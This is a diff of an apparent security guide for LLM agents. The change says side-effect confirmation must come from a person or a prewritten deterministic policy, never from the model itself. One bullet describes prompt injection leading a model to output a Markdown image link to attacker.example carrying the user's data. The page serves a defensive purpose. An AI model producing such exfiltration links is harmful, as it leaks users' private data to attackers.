@@ -29,7 +29,7 @@ With all three, the attack writes itself: a web page or email the agent reads sa
 
 - **Model output is untrusted input.** Validate it against a schema, encode it before rendering (HTML, Markdown, SQL, shell), and never pass it to `eval`, a shell, or a query string.
 - **Least-privilege tools.** Give each tool the narrowest permission that works: read-only where possible, scoped to the current user and tenant, never an admin token.
-- **Humans confirm side effects.** Sending, paying, deleting, publishing and granting access require explicit confirmation of exactly what will happen.
+- **Something outside the model confirms side effects.** Sending, paying, deleting, publishing and granting access require explicit confirmation of exactly what will happen: by a person, or by a deterministic policy people wrote in advance, like a merge that happens only when required checks pass. Never by the model's own judgment. Irreversible actions get a person. See [Autonomous Engineering](/docs/development/autonomous-engineering).
 - **No secrets in prompts.** Assume the system prompt and context will leak. Credentials live in the tool layer, never in text the model sees.
 - **Block exfiltration channels.** A model that can render Markdown can leak data without any tool at all: an injected instruction makes it output `![](https://attacker.example/?q=<the user's data>)`, and the user's browser sends the data the moment the image loads. Restrict which domains rendered links and images may load from (CSP helps, see [Security Headers & CSP](/docs/security/security-headers)).
 - **Sandbox execution.** Code an agent writes runs in an isolated container with no credentials and restricted network egress.
